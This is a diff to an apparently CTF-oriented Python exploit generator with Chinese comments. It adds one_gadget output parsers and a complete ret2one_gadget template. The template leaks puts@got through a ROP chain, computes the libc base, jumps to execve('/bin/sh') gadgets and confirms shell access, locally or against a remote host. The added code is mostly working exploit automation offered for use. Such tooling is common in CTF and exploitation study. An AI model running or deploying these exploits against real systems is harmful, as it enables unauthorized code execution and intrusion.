@@ -25,6 +25,7 @@ import glob
 import json
 import os
 import re
+import shutil
 import subprocess
 import sys
 import tempfile
@@ -285,6 +286,76 @@ def one_gadget_offsets(libc_path):
         return [int(m, 16) for m in re.findall(r"^(0x[0-9a-fA-F]+)", r.stdout, re.M)]
     except Exception:
         return []
+
+
+def parse_one_gadget_raw(text):
+    """解析 `one_gadget --raw` 的输出：空格分隔的 16 进制偏移列表。
+
+    示例输入：'0x4f2c5 0x4f322 0x10a38c\\n'
+    纯函数，不依赖 pwntools，可直接单测。
+    """
+    out = []
+    for tok in text.split():
+        try:
+            out.append(int(tok, 0))
+        except ValueError:
+            pass
+    return out
+
+
+def parse_one_gadget_constraints(text):
+    """解析 `one_gadget` 默认输出，返回 {偏移: 约束字符串}。
+
+    默认输出形如：
+        0x4f2c5 execve("/bin/sh", rsp+0x40, environ)
+        constraints:
+          [rsp+0x40] == NULL
+    多行约束用 '; ' 连接；没有约束行的偏移映射为空串。
+    纯函数，不依赖 pwntools，可直接单测。
+    """
+    cons = {}
+    cur = None
+    for line in text.splitlines():
+        m = re.match(r"^(0x[0-9a-fA-F]+)\s+(?:execve|posix_spawn)\(", line)
+        if m:
+            cur = int(m.group(1), 16)
+            cons[cur] = ""
+            continue
+        if cur is None:
+            continue
+        s = line.strip()
+        if not s or s == "constraints:":
+            continue
+        cons[cur] = (cons[cur] + "; " + s) if cons[cur] else s
+    return cons
+
+
+def one_gadget_candidates(libc_path):
+    """调 one_gadget 拿 (偏移列表, {偏移: 约束})。
+
+    先跑 `one_gadget --raw` 拿偏移（顺序即推荐顺序），再跑默认输出拿约束。
+    没装 one_gadget 或两次调用都失败时返回 ([], {})，调用方负责提示并退出。
+    """
+    if shutil.which("one_gadget") is None:
+        return [], {}
+    offsets = []
+    try:
+        r = subprocess.run(["one_gadget", "--raw", libc_path],
+                           capture_output=True, text=True, timeout=60)
+        offsets = parse_one_gadget_raw(r.stdout)
+    except Exception:
+        offsets = []
+    cons = {}
+    try:
+        r = subprocess.run(["one_gadget", libc_path],
+                           capture_output=True, text=True, timeout=60)
+        cons = parse_one_gadget_constraints(r.stdout)
+    except Exception:
+        cons = {}
+    if not offsets and cons:
+        # --raw 没出结果时，用默认输出里的偏移兜底（顺序即推荐顺序）
+        offsets = list(cons)
+    return offsets, cons
 
 
 def suggestion(reason):
@@ -3239,6 +3310,7 @@ def attempt_og(off, align):
     # one_gadget 回退：正常 pop_rdi/system 链失败时逐个试
     try:
         io = start()
+        prelude(io)
         io.sendline(leak_stage(align))
         leak = read_leak(io)
         if not leak or not leak_is_sane(leak):
@@ -3294,6 +3366,170 @@ if __name__ == "__main__":
         io.sendline(leak_stage(a))
         leak = read_leak(io)
         io.sendline(shell_stage(leak, 1 - (a & 1)))
+        io.interactive()
+'''
+
+
+RET2ONE_GADGET_TEMPLATE = r'''#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+# 题目：{title} | 类型：ret2one_gadget（泄漏 -> one_gadget 直跳） | 架构：{arch}
+# 生成：autoexp.py（本地 CHECK 通过后再标 PASS，远程单独验证）
+# 思路：puts(puts@got) 泄漏 libc 基址 -> 逐个试 one_gadget 偏移 -> 直跳 execve("/bin/sh")
+# 阶段：recon -> offset -> address(leak) -> primitive(ROP 读写) -> target
+# 注意：one_gadget 有约束条件（如 [r15]==NULL、rsp 对齐），不满足时会失败；
+#       每个偏移的约束写在 OG_CONSTRAINTS 里，attempt 日志会打印出来（只打印，不做预判）
+from pwn import *
+import itertools
+import os, sys
+
+# ================= 可改参数 =================
+BIN = os.path.abspath(os.environ.get("BIN", sys.argv[1] if len(sys.argv) > 1 else {binary_rel!r}))
+OG_CANDIDATES = {og_candidates!r}   # [(libc 路径, [偏移...], {{偏移: 约束}})]，按 one_gadget 推荐顺序
+OFFSET = int(os.environ.get("PADDING", {padding!r}))
+MAIN = {main!r}
+ALIGN = int(os.environ.get("ALIGN", {align!r}))
+HOST = os.environ.get("HOST", "")
+PORT = int(os.environ.get("PORT", "0"))
+LOADER = os.environ.get("LOADER", {loader!r})
+LIBDIR = os.environ.get("LIBDIR", {libdir!r})
+# ============================================
+
+context.binary = elf = ELF(BIN, checksec=False)
+context.arch = elf.arch
+context.log_level = os.environ.get("LOG", "debug")
+
+rop = ROP(elf)
+def _g(seq):
+    r = rop.find_gadget(seq)
+    return r[0] if r else None
+POP_RDI = _g(["pop rdi", "ret"])
+RET = _g(["ret"])
+if POP_RDI is None:
+    log.failure("ret2one_gadget: 二进制内没有 pop rdi; ret；stage1 的 puts(puts@got) 依赖它，"
+                "此时还没有 libc 基址，不能改用 libc gadget。请改 --mode ret2csu/srop 或手工")
+    sys.exit(2)
+if RET is None:
+    log.failure("ret2one_gadget: 二进制内没有 ret gadget，无法做栈对齐")
+    sys.exit(2)
+
+PRE_WAIT = {pre_wait!r}
+PRE_SEND = {pre_send!r}
+
+def _b(x):
+    return x.encode().decode("unicode_escape").encode("latin1")
+
+def prelude(io):
+    for w, s in zip_longest(PRE_WAIT, PRE_SEND, fillvalue=""):
+        if w:
+            io.recvuntil(_b(w), timeout=5)
+        if s:
+            io.send(_b(s))
+PUTS_PLT = elf.plt["puts"]
+PUTS_GOT = elf.got["puts"]
+
+def start():
+    if HOST:
+        return remote(HOST, PORT)
+    if LOADER:
+        return process([LOADER, "--library-path", LIBDIR, os.path.abspath(BIN)])
+    return process(BIN)
+
+def leak_stage(align):
+    chain = [POP_RDI, PUTS_GOT, PUTS_PLT, elf.sym[MAIN]]
+    return flat({{OFFSET: [RET] * align + chain}})
+
+def read_leak(io, puts_off):
+    want = 6 if elf.bits == 64 else 4
+    for _ in range(30):
+        try:
+            line = io.recvline(timeout=2)
+        except EOFError:
+            return None
+        if not line:
+            return None
+        data = line.rstrip(b"\r\n")
+        if len(data) >= want:
+            data = data[-want:]
+            v = u64(data.ljust(8, b"\x00")) if elf.bits == 64 else u32(data)
+            if v > 0x10000 and ((v - puts_off) & 0xfff) == 0:
+                return v
+    return None
+
+def attempt_og(align, path, og, constraints):
+    # 泄漏 puts 算基址，再直跳 libc_base + one_gadget；约束只打印，不做预判
+    try:
+        libc = ELF(path, checksec=False)
+        off = libc.sym.get("puts")
+        if not off:
+            return False
+        io = start()
+        prelude(io)
+        io.sendline(leak_stage(align))
+        leak = read_leak(io, off)
+        if not leak:
+            return False
+        base = leak - off
+        if (base & 0xfff) or ((off & 0xfff) != (leak & 0xfff)):
+            return False
+        cand = base + og
+        log.info(f"one_gadget {{hex(cand)}} 约束: {{constraints.get(og) or '-'}}")
+        io.sendline(flat({{OFFSET: [RET] * align + [cand]}}))
+        sleep(0.5)
+        io.sendline(b"echo __PWNED__; id; exit")
+        return b"__PWNED__" in io.recvall(timeout=3)
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
+        return False
+
+def check():
+    for a in (0, 1, 2):
+        for path, offsets, constraints in OG_CANDIDATES:
+            for og in offsets:
+                ok = attempt_og(a, path, og, constraints)
+                print(f"[{{'OK' if ok else '--'}}] align={{a}} libc={{path}} og={{hex(og)}}")
+                if ok:
+                    return a, path, og
+    return None
+
+def deliver(a, path, og):
+    # CHECK 通过后重发一次完整 exploit，返回交互 io；泄漏失败返回 None
+    io = start()
+    prelude(io)
+    io.sendline(leak_stage(a))
+    libc = ELF(path, checksec=False)
+    leak = read_leak(io, libc.sym["puts"])
+    if not leak:
+        return None
+    io.sendline(flat({{OFFSET: [RET] * a + [leak - libc.sym["puts"] + og]}}))
+    return io
+
+if __name__ == "__main__":
+    if elf.pie:
+        log.warning("PIE：elf 基址仍需额外泄漏；本模板只处理 libc 泄漏")
+    if HOST:
+        r = check()
+        if r is None:
+            log.failure("远程没打通：确认 LIBC 版本和 OFFSET")
+            sys.exit(1)
+        io = deliver(*r)
+        if io is None:
+            log.failure("远程泄漏失败：没读到 puts 地址")
+            sys.exit(1)
+        io.interactive()
+    elif os.environ.get("CHECK"):
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
+    else:
+        r = check()
+        if r is None:
+            log.failure("0/1/2 × 全部 one_gadget 都没打通：确认 LIBC 版本和 OFFSET")
+            sys.exit(1)
+        io = deliver(*r)
+        if io is None:
+            log.failure("泄漏失败：没读到 puts 地址")
+            sys.exit(1)
         io.interactive()
 '''
 
@@ -3391,7 +3627,7 @@ def main():
     ap.add_argument("--symbol")
     ap.add_argument("--return-sym", default="main",
                     help="ret2libc: 泄漏后返回的符号（默认 main；可用 repeater）")
-    ap.add_argument("--mode", choices=["auto", "ret2win", "ret2libc", "ret2csu", "srop",
+    ap.add_argument("--mode", choices=["auto", "ret2win", "ret2libc", "ret2one_gadget", "ret2csu", "srop",
                                        "pie-partial", "pie-leak-fmt", "fmt-leak-win",
                                        "strlen-append", "fmtstr", "fmt-write",
                                        "fmt-two-stage", "fmt-menu", "fmt-bytewise",
@@ -4002,6 +4238,45 @@ def main():
         code = FMTSTR_TEMPLATE.format(
             fmt_offset=0, target_sym=args.fmt_target_sym,
             write_size=args.write_size, numbwritten=args.numbwritten, **common
+        )
+    elif mode == "ret2one_gadget":
+        if elf.bits != 64:
+            sys.exit("[-] ret2one_gadget 目前只支持 64 位")
+        if "puts" not in (elf.plt or {}) or "puts" not in (elf.got or {}):
+            sys.exit("[-] ret2one_gadget 需要 puts@plt/got 做泄漏")
+        if shutil.which("one_gadget") is None:
+            print("[-] 未安装 one_gadget：gem install one_gadget 后再试")
+            sys.exit(2)
+        ret_sym = args.return_sym or "main"
+        if ret_sym not in elf.symbols:
+            sys.exit(f"[-] 找不到 {ret_sym} 符号，无法做二次利用")
+        if args.libc and args.libc != "auto":
+            libc_path = os.path.abspath(args.libc)
+            offsets, cons = one_gadget_candidates(libc_path)
+            if not offsets:
+                print(f"[-] one_gadget 在 {libc_path} 里没找到可用偏移")
+                sys.exit(2)
+            print(f"[*] one_gadget 候选: {[hex(x) for x in offsets]}")
+            for off in offsets:
+                print(f"[*]   {hex(off)} 约束: {cons.get(off) or '-'}")
+            cands = [(libc_path, offsets, cons)]
+        else:
+            paths = find_libcs(elf, args.binary)
+            if not paths:
+                sys.exit("[-] 本地没有匹配架构的 libc；请用 --libc 指定")
+            print(f"[*] 本地 libc 候选: {paths}")
+            cands = []
+            for p in paths:
+                offsets, cons = one_gadget_candidates(p)
+                if offsets:
+                    cands.append((p, offsets, cons))
+                    print(f"[*] one_gadget {p}: {[hex(x) for x in offsets]}")
+            if not cands:
+                print("[-] 所有本地 libc 候选都没跑出 one_gadget 偏移")
+                sys.exit(2)
+        code = RET2ONE_GADGET_TEMPLATE.format(
+            main=ret_sym, og_candidates=cands,
+            loader=args.loader, libdir=args.libdir, **common
         )
     else:
         ret_sym = args.return_sym or "main"
